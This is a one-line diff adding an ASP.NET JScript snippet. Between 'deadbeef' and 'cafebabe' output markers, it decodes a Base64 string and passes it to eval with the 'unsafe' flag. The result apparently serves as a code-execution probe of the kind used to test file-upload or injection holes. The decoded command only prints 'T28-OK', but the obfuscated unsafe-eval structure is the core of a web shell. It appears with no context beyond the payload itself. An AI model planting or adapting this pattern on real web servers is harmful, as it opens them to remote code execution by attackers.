@@ -1,0 +1,1 @@
+Response.Write("dead"+"beef");var err:Exception;try{eval(System.Text.Encoding.GetEncoding("UTF-8").GetString(System.Convert.FromBase64String("UmVzcG9uc2UuV3JpdGUoIlQyOC1PSyIpOw==")),"unsafe");}catch(err){Response.Write("ERROR:// "+err.message);}Response.Write("cafe"+"babe");Response.End();
